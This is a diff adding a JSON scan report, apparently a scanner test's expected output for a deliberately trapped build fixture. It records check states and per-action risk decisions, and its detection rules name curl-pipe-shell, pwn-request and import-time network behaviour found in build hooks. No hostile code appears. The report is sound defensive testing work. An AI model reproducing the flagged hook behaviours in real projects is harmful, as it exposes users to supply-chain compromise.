+          "reason": "tool not installed",
+          "state": "unavailable"
+        },
+        {
+          "check": "cookie-flags",
+          "item_id": "Makefile",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "cookie-flags",
+          "item_id": "README.md",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "cookie-flags",
+          "item_id": "binding.gyp",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "cookie-flags",
+          "item_id": "build.rs",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "cookie-flags",
+          "item_id": "cmd/gen.go",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "cookie-flags",
+          "item_id": "hatch_build.py",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "cookie-flags",
+          "item_id": "pyproject.toml",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "cookie-flags",
+          "item_id": "setup.cfg",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-curl-pipe-shell",
+          "item_id": "Makefile",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-curl-pipe-shell",
+          "item_id": "README.md",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-curl-pipe-shell",
+          "item_id": "binding.gyp",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-curl-pipe-shell",
+          "item_id": "build.rs",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-curl-pipe-shell",
+          "item_id": "cmd/gen.go",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-curl-pipe-shell",
+          "item_id": "hatch_build.py",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-curl-pipe-shell",
+          "item_id": "pyproject.toml",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-curl-pipe-shell",
+          "item_id": "setup.cfg",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-pwn-request",
+          "item_id": "Makefile",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-pwn-request",
+          "item_id": "README.md",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-pwn-request",
+          "item_id": "binding.gyp",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-pwn-request",
+          "item_id": "build.rs",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-pwn-request",
+          "item_id": "cmd/gen.go",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-pwn-request",
+          "item_id": "hatch_build.py",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-pwn-request",
+          "item_id": "pyproject.toml",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-pwn-request",
+          "item_id": "setup.cfg",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-unpinned-action",
+          "item_id": "Makefile",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-unpinned-action",
+          "item_id": "README.md",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-unpinned-action",
+          "item_id": "binding.gyp",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-unpinned-action",
+          "item_id": "build.rs",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-unpinned-action",
+          "item_id": "cmd/gen.go",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-unpinned-action",
+          "item_id": "hatch_build.py",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-unpinned-action",
+          "item_id": "pyproject.toml",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "gha-unpinned-action",
+          "item_id": "setup.cfg",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "guarddog",
+          "item_id": "pyproject.toml",
+          "reason": "tool not installed",
+          "state": "unavailable"
+        },
+        {
+          "check": "guarddog",
+          "item_id": "setup.cfg",
+          "reason": "tool not installed",
+          "state": "unavailable"
+        },
+        {
+          "check": "import-time-network",
+          "item_id": "Makefile",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "import-time-network",
+          "item_id": "README.md",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "import-time-network",
+          "item_id": "binding.gyp",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "import-time-network",
+          "item_id": "build.rs",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "import-time-network",
+          "item_id": "cmd/gen.go",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "import-time-network",
+          "item_id": "hatch_build.py",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "import-time-network",
+          "item_id": "pyproject.toml",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "import-time-network",
+          "item_id": "setup.cfg",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "pii-in-url",
+          "item_id": "Makefile",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "pii-in-url",
+          "item_id": "README.md",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "pii-in-url",
+          "item_id": "binding.gyp",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "pii-in-url",
+          "item_id": "build.rs",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "pii-in-url",
+          "item_id": "cmd/gen.go",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "pii-in-url",
+          "item_id": "hatch_build.py",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "pii-in-url",
+          "item_id": "pyproject.toml",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "pii-in-url",
+          "item_id": "setup.cfg",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "semgrep",
+          "item_id": "README.md",
+          "reason": "tool not installed",
+          "state": "unavailable"
+        },
+        {
+          "check": "semgrep",
+          "item_id": "build.rs",
+          "reason": "tool not installed",
+          "state": "unavailable"
+        },
+        {
+          "check": "semgrep",
+          "item_id": "cmd/gen.go",
+          "reason": "tool not installed",
+          "state": "unavailable"
+        },
+        {
+          "check": "semgrep",
+          "item_id": "hatch_build.py",
+          "reason": "tool not installed",
+          "state": "unavailable"
+        },
+        {
+          "check": "semgrep",
+          "item_id": "pyproject.toml",
+          "reason": "tool not installed",
+          "state": "unavailable"
+        },
+        {
+          "check": "semgrep",
+          "item_id": "setup.cfg",
+          "reason": "tool not installed",
+          "state": "unavailable"
+        },
+        {
+          "check": "third-party-script",
+          "item_id": "Makefile",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "third-party-script",
+          "item_id": "README.md",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "third-party-script",
+          "item_id": "binding.gyp",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "third-party-script",
+          "item_id": "build.rs",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "third-party-script",
+          "item_id": "cmd/gen.go",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "third-party-script",
+          "item_id": "hatch_build.py",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "third-party-script",
+          "item_id": "pyproject.toml",
+          "reason": "",
+          "state": "completed"
+        },
+        {
+          "check": "third-party-script",
+          "item_id": "setup.cfg",
+          "reason": "",
+          "state": "completed"
+        }
+      ],
+      "omitted_detail_counts": {}
+    },
+    "fetched_via": "local path (copied)",
+    "files": 8,
+    "maintainer_annotations": null,
+    "manifest_digest": "sha256:838019fdb4329e492e6f6408789db46ec0497f22ad4c67c65b8a098546e5cdb6",
+    "mode": "local (no docker)",
+    "origin": "local://tests/fixtures/trap-build",
+    "owners": {
+      "unowned": {
+        "critical": 0,
+        "high": 7,
+        "info": 0,
+        "low": 2,
+        "medium": 4
+      }
+    },
+    "pii_redacted": true,
+    "policy": {
+      "allow_target_waivers": false,
+      "allowed_capabilities": null,
+      "allowed_hosts": null,
+      "annotations": {},
+      "consumer": false,
+      "denied_actions": [],
+      "diagnostics": [],
+      "digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
+      "enforcement": "advisory",
+      "hold_reason": "",
+      "id": "builtin",
+      "limits": {},
+      "max_exception_lifetime_seconds": 0,
+      "organization": "",
+      "permitted_exception_issuers": [],
+      "required_checks": {
+        "download": [
+          "bounded-selection",
+          "origin-transfer-policy",
+          "resource-budget",
+          "safe-staging"
+        ],
+        "execute": [
+          "capabilities",
+          "constrained-handoff",
+          "dependency-closure",
+          "entry-point",
+          "identity",
+          "inventory",
+          "runtime-identity",
+          "static-checks"
+        ],
+        "extract": [
+          "container-supported",
+          "extract-plan",
+          "member-inventory"
+        ],
+        "inspect-isolated": [
+          "bounded-inputs",
+          "disposable-state",
+          "isolation-opt-in",
+          "network-policy",
+          "pinned-environment",
+          "sandbox-available"
+        ],
+        "install": [
+          "bytes-verified",
+          "dependency-closure",
+          "hooks-resolved",
+          "identity",
+          "inventory",
+          "offline-consumption",
+          "static-scanners"
+        ],
+        "load": [
+          "digest-reconciliation",
+          "external-data-resolved",
+          "identity",
+          "inventory",
+          "loader-config",
+          "model-assets",
+          "structural-inspection"
+        ],
+        "open": [
+          "editor-surface",
+          "identity",
+          "inventory",
+          "verified-snapshot"
+        ]
+      },
+      "rule_overrides": {},
+      "signer": "",
+      "source": "builtin",
+      "suppressions": 0,
+      "trusted": true,
+      "validity": {}
+    },
+    "privacy_mode": "full",
+    "privacy_profile": "Privacy profile: 0 tracker vendor(s), 0 third-party host(s), 0 PII item(s)",
+    "privacy_summary": {
+      "network": [
+        "python module scope"
+      ],
+      "transparency": [
+        "no privacy policy file"
+      ]
+    },
+    "profile": "balanced",
+    "ref": null,
+    "resolved_revision": "sha256:838019fdb4329e492e6f6408789db46ec0497f22ad4c67c65b8a098546e5cdb6",
+    "ruleset": "92559dde022f",
+    "ruleset_version": "1.0.0",
+    "safety": {
+      "actions": [
+        "download",
+        "execute",
+        "extract",
+        "inspect-isolated",
+        "install",
+        "load",
+        "open"
+      ],
+      "coverage": {
+        "archive": {
+          "eligible": 0,
+          "failed": 0,
+          "inspected": 0,
+          "partial": 0,
+          "skipped": 0
+        },
+        "bytes_eligible": 706,
+        "bytes_inspected": 461,
+        "dependency": {
+          "eligible": 0,
+          "failed": 0,
+          "inspected": 0,
+          "partial": 0,
+          "skipped": 0
+        },
+        "manifest": {
+          "eligible": 8,
+          "failed": 0,
+          "inspected": 8,
+          "partial": 0,
+          "skipped": 0
+        },
+        "model": {
+          "eligible": 0,
+          "failed": 0,
+          "inspected": 0,
+          "partial": 0,
+          "skipped": 0
+        },
+        "omitted_detail_counts": {},
+        "payload": {
+          "eligible": 0,
+          "failed": 0,
+          "inspected": 0,
+          "partial": 0,
+          "skipped": 0
+        },
+        "ranges": [
+          {
+            "end": 461,
+            "start": 0
+          }
+        ],
+        "schema": "coverage",
+        "schema_version": 1,
+        "text": {
+          "eligible": 6,
+          "failed": 0,
+          "inspected": 6,
+          "partial": 0,
+          "skipped": 0
+        },
+        "unknown_totals": []
+      },
+      "decisions": {
+        "download": {
+          "action": "download",
+          "decisive_evidence_ids": [
+            "import-time-network@hatch_build.py:2#10",
+            "make-just-hooks@Makefile:2#11",
+            "node-gyp-action@binding.gyp:1#7",
+            "pip-build-hook@pyproject.toml:3#9",
+            "privacy-doc@(repo):0#12",
+            "rust-build-rs@build.rs:2#8"
+          ],
+          "details": [],
+          "enforcement": "advisory",
+          "missing_checks": [],
+          "next_step": "Review the remaining warnings and explicitly accept them for this exact digest, action and policy.",
+          "outcome": "REVIEW",
+          "policy_digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
+          "reason_codes": [
+            "REVIEW_REQUIRED"
+          ],
+          "required_environment": {
+            "network": "restricted",
+            "quarantine_only": true,
+            "selected_paths": [],
+            "target_platform": {
+              "arch": "<host-arch>",
+              "os": "<host-os>"
+            }
+          },
+          "risk": "YELLOW",
+          "schema": "decision",
+          "schema_version": 1,
+          "subject_digest": "sha256:838019fdb4329e492e6f6408789db46ec0497f22ad4c67c65b8a098546e5cdb6",
+          "validity": {
+            "not_after": null
+          }
+        },
+        "execute": {
+          "action": "execute",
+          "decisive_evidence_ids": [
+            "import-time-network@hatch_build.py:2#10",
+            "make-just-hooks@Makefile:2#11",
+            "node-gyp-action@binding.gyp:1#7",
+            "pip-build-hook@pyproject.toml:3#9",
+            "privacy-doc@(repo):0#12",
+            "rust-build-rs@build.rs:2#8"
+          ],
+          "details": [
+            {
+              "check": "dependency-closure",
+              "code": "CHECK_MISSING",
+              "reason": "dependency advisory evidence missing",
+              "status": "missing"
+            },
+            {
+              "check": "static-checks",
+              "code": "CHECK_MISSING",
+              "reason": "gitleaks did not run",
+              "status": "missing"
+            }
+          ],
+          "enforcement": "advisory",
+          "missing_checks": [
+            "dependency-closure",
+            "static-checks"
+          ],
+          "next_step": "Provide the missing required evidence for execute: dependency-closure, static-checks.",
+          "outcome": "INSUFFICIENT",
+          "policy_digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
+          "reason_codes": [
+            "CHECK_MISSING",
+            "REVIEW_REQUIRED"
+          ],
+          "required_environment": {
+            "constrained_handoff": true,
+            "selected_paths": [],
+            "target_platform": {
+              "arch": "<host-arch>",
+              "os": "<host-os>"
+            }
+          },
+          "risk": "YELLOW",
+          "schema": "decision",
+          "schema_version": 1,
+          "subject_digest": "sha256:838019fdb4329e492e6f6408789db46ec0497f22ad4c67c65b8a098546e5cdb6",
+          "validity": {
+            "not_after": null
+          }
+        },
+        "extract": {
+          "action": "extract",
+          "decisive_evidence_ids": [
+            "import-time-network@hatch_build.py:2#10",
+            "make-just-hooks@Makefile:2#11",
+            "node-gyp-action@binding.gyp:1#7",
+            "pip-build-hook@pyproject.toml:3#9",
+            "privacy-doc@(repo):0#12",
+            "rust-build-rs@build.rs:2#8"
+          ],
+          "details": [
+            {
+              "check": "container-supported",
+              "code": "CHECK_MISSING",
+              "reason": "no supported container",
+              "status": "missing"
+            },
+            {
+              "check": "extract-plan",
+              "code": "CHECK_MISSING",
+              "reason": "bounded extraction plan unavailable",
+              "status": "missing"
+            },
+            {
+              "check": "member-inventory",
+              "code": "CHECK_MISSING",
+              "reason": "no container inventory",
+              "status": "missing"
+            }
+          ],
+          "enforcement": "advisory",
+          "missing_checks": [
+            "container-supported",
+            "extract-plan",
+            "member-inventory"
+          ],
+          "next_step": "Provide the missing required evidence for extract: container-supported, extract-plan, member-inventory.",
+          "outcome": "INSUFFICIENT",
+          "policy_digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
+          "reason_codes": [
+            "CHECK_MISSING",
+            "REVIEW_REQUIRED"
+          ],
+          "required_environment": {
+            "private_root": true,
+            "selected_paths": [],
+            "target_platform": {
+              "arch": "<host-arch>",
+              "os": "<host-os>"
+            }
+          },
+          "risk": "YELLOW",
+          "schema": "decision",
+          "schema_version": 1,
+          "subject_digest": "sha256:838019fdb4329e492e6f6408789db46ec0497f22ad4c67c65b8a098546e5cdb6",
+          "validity": {
+            "not_after": null
+          }
+        },
+        "inspect-isolated": {
+          "action": "inspect-isolated",
+          "decisive_evidence_ids": [
+            "import-time-network@hatch_build.py:2#10",
+            "make-just-hooks@Makefile:2#11",
+            "node-gyp-action@binding.gyp:1#7",
+            "pip-build-hook@pyproject.toml:3#9",
+            "privacy-doc@(repo):0#12",
+            "rust-build-rs@build.rs:2#8"
+          ],
+          "details": [
+            {
+              "check": "bounded-inputs",
+              "code": "CHECK_MISSING",
+              "reason": "no isolated input plan",
+              "status": "missing"
+            },
+            {
+              "check": "disposable-state",
+              "code": "CHECK_MISSING",
+              "reason": "no disposable observation state",
+              "status": "missing"
+            },
+            {
+              "check": "isolation-opt-in",
+              "code": "CHECK_MISSING",
+              "reason": "isolated observation was not requested",
+              "status": "missing"
+            },
+            {
+              "check": "network-policy",
+              "code": "CHECK_MISSING",
+              "reason": "no isolated network policy",
+              "status": "missing"
+            },
+            {
+              "check": "pinned-environment",
+              "code": "CHECK_MISSING",
+              "reason": "no pinned observation environment",
+              "status": "missing"
+            },
+            {
+              "check": "sandbox-available",
+              "code": "CHECK_MISSING",
+              "reason": "no approved sandbox selected",
+              "status": "missing"
+            }
+          ],
+          "enforcement": "advisory",
+          "missing_checks": [
+            "bounded-inputs",
+            "disposable-state",
+            "isolation-opt-in",
+            "network-policy",
+            "pinned-environment",
+            "sandbox-available"
+          ],
+          "next_step": "Provide the missing required evidence for inspect-isolated: bounded-inputs, disposable-state, isolation-opt-in, network-policy, pinned-environment, sandbox-available.",
+          "outcome": "INSUFFICIENT",
+          "policy_digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
+          "reason_codes": [
+            "CHECK_MISSING",
+            "REVIEW_REQUIRED"
+          ],
+          "required_environment": {
+            "disposable": true,
+            "network": "denied",
+            "sandbox": "required",
+            "selected_paths": [],
+            "target_platform": {
+              "arch": "<host-arch>",
+              "os": "<host-os>"
+            }
+          },
+          "risk": "YELLOW",
+          "schema": "decision",
+          "schema_version": 1,
+          "subject_digest": "sha256:838019fdb4329e492e6f6408789db46ec0497f22ad4c67c65b8a098546e5cdb6",
+          "validity": {
+            "not_after": null
+          }
+        },
+        "install": {
+          "action": "install",
+          "decisive_evidence_ids": [
+            "import-time-network@hatch_build.py:2#10",
+            "make-just-hooks@Makefile:2#11",
+            "node-gyp-action@binding.gyp:1#7",
+            "pip-build-hook@pyproject.toml:3#9",
+            "privacy-doc@(repo):0#12",
+            "rust-build-rs@build.rs:2#8"
+          ],
+          "details": [
+            {
+              "check": "dependency-closure",
+              "code": "CHECK_MISSING",
+              "reason": "dependency advisory evidence missing",
+              "status": "missing"
+            },
+            {
+              "check": "static-scanners",
+              "code": "CHECK_MISSING",
+              "reason": "gitleaks did not run",
+              "status": "missing"
+            }
+          ],
+          "enforcement": "advisory",
+          "missing_checks": [
+            "dependency-closure",
+            "static-scanners"
+          ],
+          "next_step": "Provide the missing required evidence for install: dependency-closure, static-scanners.",
+          "outcome": "INSUFFICIENT",
+          "policy_digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
+          "reason_codes": [
+            "CHECK_MISSING",
+            "REVIEW_REQUIRED"
+          ],
+          "required_environment": {
+            "fresh_resolution": false,
+            "offline_consumption": true,
+            "selected_paths": [],
+            "target_platform": {
+              "arch": "<host-arch>",
+              "os": "<host-os>"
+            }
+          },
+          "risk": "YELLOW",
+          "schema": "decision",
+          "schema_version": 1,
+          "subject_digest": "sha256:838019fdb4329e492e6f6408789db46ec0497f22ad4c67c65b8a098546e5cdb6",
+          "validity": {
+            "not_after": null
+          }
+        },
+        "load": {
+          "action": "load",
+          "decisive_evidence_ids": [
+            "import-time-network@hatch_build.py:2#10",
+            "make-just-hooks@Makefile:2#11",
+            "node-gyp-action@binding.gyp:1#7",
+            "pip-build-hook@pyproject.toml:3#9",
+            "privacy-doc@(repo):0#12",
+            "rust-build-rs@build.rs:2#8"
+          ],
+          "details": [
+            {
+              "check": "digest-reconciliation",
+              "code": "CHECK_MISSING",
+              "reason": "expected digest reconciliation incomplete",
+              "status": "missing"
+            },
+            {
+              "check": "loader-config",
+              "code": "CHECK_MISSING",
+              "reason": "loader not named",
+              "status": "missing"
+            },
+            {
+              "check": "model-assets",
+              "code": "CHECK_MISSING",
+              "reason": "no model assets selected",
+              "status": "missing"
+            },
+            {
+              "check": "structural-inspection",
+              "code": "CHECK_MISSING",
+              "reason": "no model assets selected",
+              "status": "missing"
+            }
+          ],
+          "enforcement": "advisory",
+          "missing_checks": [
+            "digest-reconciliation",
+            "loader-config",
+            "model-assets",
+            "structural-inspection"
+          ],
+          "next_step": "Provide the missing required evidence for load: digest-reconciliation, loader-config, model-assets, structural-inspection.",
+          "outcome": "INSUFFICIENT",
+          "policy_digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
+          "reason_codes": [
+            "CHECK_MISSING",
+            "REVIEW_REQUIRED"
+          ],
+          "required_environment": {
+            "data_only": true,
+            "loader": null,
+            "selected_paths": [],
+            "target_platform": {
+              "arch": "<host-arch>",
+              "os": "<host-os>"
+            }
+          },
+          "risk": "YELLOW",
+          "schema": "decision",
+          "schema_version": 1,
+          "subject_digest": "sha256:838019fdb4329e492e6f6408789db46ec0497f22ad4c67c65b8a098546e5cdb6",
+          "validity": {
+            "not_after": null
+          }
+        },
+        "open": {
+          "action": "open",
+          "decisive_evidence_ids": [
+            "import-time-network@hatch_build.py:2#10",
+            "make-just-hooks@Makefile:2#11",
+            "node-gyp-action@binding.gyp:1#7",
+            "pip-build-hook@pyproject.toml:3#9",
+            "privacy-doc@(repo):0#12",
+            "rust-build-rs@build.rs:2#8"
+          ],
+          "details": [],
+          "enforcement": "advisory",
+          "missing_checks": [],
+          "next_step": "Review the remaining warnings and explicitly accept them for this exact digest, action and policy.",
+          "outcome": "REVIEW",
+          "policy_digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
+          "reason_codes": [
+            "REVIEW_REQUIRED"
+          ],
+          "required_environment": {
+            "editor_checks": true,
+            "selected_paths": [],
+            "target_platform": {
+              "arch": "<host-arch>",
+              "os": "<host-os>"
+            }
+          },
+          "risk": "YELLOW",
+          "schema": "decision",
+          "schema_version": 1,
+          "subject_digest": "sha256:838019fdb4329e492e6f6408789db46ec0497f22ad4c67c65b8a098546e5cdb6",
+          "validity": {
+            "not_after": null
+          }
+        }
+      },
+      "enforcement": "advisory",
+      "exceptions": [],
+      "identity": {
+        "commit": null,
+        "ref": null,
+        "subject_digest": "sha256:838019fdb4329e492e6f6408789db46ec0497f22ad4c67c65b8a098546e5cdb6",
+        "target": "tests/fixtures/trap-build"
+      },
+      "policy": {
+        "allow_target_waivers": false,
+        "allowed_capabilities": null,
+        "allowed_hosts": null,
+        "annotations": {},
+        "consumer": false,
+        "denied_actions": [],
+        "diagnostics": [],
+        "digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
+        "enforcement": "advisory",
+        "hold_reason": "",
+        "id": "builtin",
+        "limits": {},
+        "max_exception_lifetime_seconds": 0,
+        "organization": "",
+        "permitted_exception_issuers": [],
+        "required_checks": {
+          "download": [
+            "bounded-selection",
+            "origin-transfer-policy",
+            "resource-budget",
+            "safe-staging"
+          ],
+          "execute": [
+            "capabilities",
+            "constrained-handoff",
+            "dependency-closure",
+            "entry-point",
+            "identity",
+            "inventory",
+            "runtime-identity",
+            "static-checks"
+          ],
+          "extract": [
+            "container-supported",
+            "extract-plan",
+            "member-inventory"
+          ],
+          "inspect-isolated": [
+            "bounded-inputs",
+            "disposable-state",
+            "isolation-opt-in",
+            "network-policy",
+            "pinned-environment",
+            "sandbox-available"
+          ],
+          "install": [
+            "bytes-verified",
+            "dependency-closure",
+            "hooks-resolved",
+            "identity",
+            "inventory",
+            "offline-consumption",
+            "static-scanners"
+          ],
+          "load": [
+            "digest-reconciliation",
+            "external-data-resolved",
+            "identity",
+            "inventory",
+            "loader-config",
+            "model-assets",
+            "structural-inspection"
+          ],
+          "open": [
+            "editor-surface",
+            "identity",
+            "inventory",
+            "verified-snapshot"
+          ]
+        },
+        "rule_overrides": {},
+        "signer": "",
+        "source": "builtin",
+        "suppressions": 0,
+        "trusted": true,
+        "validity": {}
+      },
+      "request": {
+        "abi": null,
+        "action": "execute",
+        "arch": "<host-arch>",
+        "budget": {},
+        "extras": [],
+        "features": [],
+        "loader": null,
+        "network": "restricted",
+        "origin": "tests/fixtures/trap-build",
+        "paths": [],
+        "policy_id": "builtin",
+        "ref": null,
+        "report_mode": "legacy",
+        "runner": null,
+        "schema": "request",
+        "schema_version": 1,
+        "scheme": "local",
+        "target_id": "tests/fixtures/trap-build",
+        "target_os": "<host-os>"
+      },
+      "requested_action": "execute",
+      "risk": "YELLOW",
+      "schema": "report-safety",
+      "schema_version": 1,
+      "tools": {
+        "agent-checks": {
+          "status": "completed",
+          "version": null
+        },
+        "bandit": {
+          "status": "unavailable",
+          "version": null
+        },
+        "guarddog": {
+          "status": "unavailable",
+          "version": null
+        },
+        "semgrep": {
+          "status": "unavailable",
+          "version": null
+        }
+      },
+      "truncated_inputs": false
+    },
+    "scan_options": {
+      "ai_demote": false,
+      "attest": false,
+      "docker": false,
+      "fast": false,
+      "judge": false,
+      "no_osv": true,
+      "no_redact": false,
+      "no_trust": true,
+      "offline_vulnerabilities": false,
+      "persona": null,
+      "policy_file": false,
+      "privacy_mode": "full",
+      "release_assets": null,
+      "secrets": false,
+      "since": null,
+      "trace": false,
+      "verify_deps": false
+    },
+    "suppressed": 0,
+    "suppressions": [],
+    "target": "tests/fixtures/trap-build"
+  },
+  "privacy_summary": {
+    "network": [
+      "python module scope"
+    ],
+    "transparency": [
+      "no privacy policy file"
+    ]
+  }
+}
